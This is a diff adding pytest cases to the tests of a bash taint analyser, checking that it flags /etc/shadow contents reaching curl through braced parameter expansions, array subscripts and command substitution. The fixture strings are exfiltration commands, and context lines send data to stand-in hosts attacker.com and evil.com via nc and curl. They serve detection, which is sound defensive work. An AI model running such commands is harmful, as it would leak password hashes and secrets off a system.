@@ -72,6 +72,21 @@ nc attacker.com 1234 <<< "$SHADOW"
         flows = analyze_bash_script(script, "shadow.sh")
         assert len(flows) >= 1
 
+    @pytest.mark.parametrize("reference", ['"${secret:-}"', '"${secret-default}"', '"${secret:0}"', '"${secret[0]}"'])
+    def test_braced_parameter_expansion_reaches_network(self, reference):
+        script = f"secret=$(cat /etc/shadow)\ncurl -d {reference} https://example.test/upload\n"
+
+        flows = analyze_bash_script(script, "shadow.sh")
+
+        assert any(flow.source_var == "secret" and flow.severity == "CRITICAL" for flow in flows)
+
+    def test_nested_braced_default_keeps_inner_taint_reference(self):
+        script = 'secret=$(cat /etc/shadow)\ncurl -d "${unset:-${secret}}" https://example.test/upload\n'
+
+        flows = analyze_bash_script(script, "shadow.sh")
+
+        assert any(flow.source_var == "secret" and flow.severity == "CRITICAL" for flow in flows)
+
 
 # ============================================================================
 # 2. Environment Variable → Network Sink (HIGH)
@@ -175,6 +190,38 @@ curl -d "$ENCODED" https://evil.com
 """
         flows = analyze_bash_script(script, "encode_exfil.sh")
         assert len(flows) >= 1
+
+    def test_braced_parameter_expansion_propagates_through_assignment(self):
+        script = 'secret=$(cat /etc/shadow)\ncopy="${secret:-}"\ncurl -d "$copy" https://example.test/upload\n'
+
+        flows = analyze_bash_script(script, "shadow.sh")
+
+        assert any(flow.source_var == "copy" and flow.severity == "CRITICAL" for flow in flows)
+
+    def test_braced_array_subscript_propagates_through_assignment(self):
+        script = 'secret=$(cat /etc/shadow)\ncopy="${secret[0]}"\ncurl -d "$copy" https://example.test/upload\n'
+
+        flows = analyze_bash_script(script, "shadow.sh")
+
+        assert any(flow.source_var == "copy" and flow.severity == "CRITICAL" for flow in flows)
+
+    def test_braced_parameter_expansion_propagates_through_command_sub(self):
+        script = (
+            'secret=$(cat /etc/shadow)\ncopy=$(printf %s "${secret:-}")\ncurl -d "$copy" https://example.test/upload\n'
+        )
+
+        flows = analyze_bash_script(script, "shadow.sh")
+
+        assert any(flow.source_var == "copy" and flow.severity == "CRITICAL" for flow in flows)
+
+    def test_braced_array_subscript_propagates_through_command_sub(self):
+        script = (
+            'secret=$(cat /etc/shadow)\ncopy=$(printf %s "${secret[0]}")\ncurl -d "$copy" https://example.test/upload\n'
+        )
+
+        flows = analyze_bash_script(script, "shadow.sh")
+
+        assert any(flow.source_var == "copy" and flow.severity == "CRITICAL" for flow in flows)
 
 
 # ============================================================================
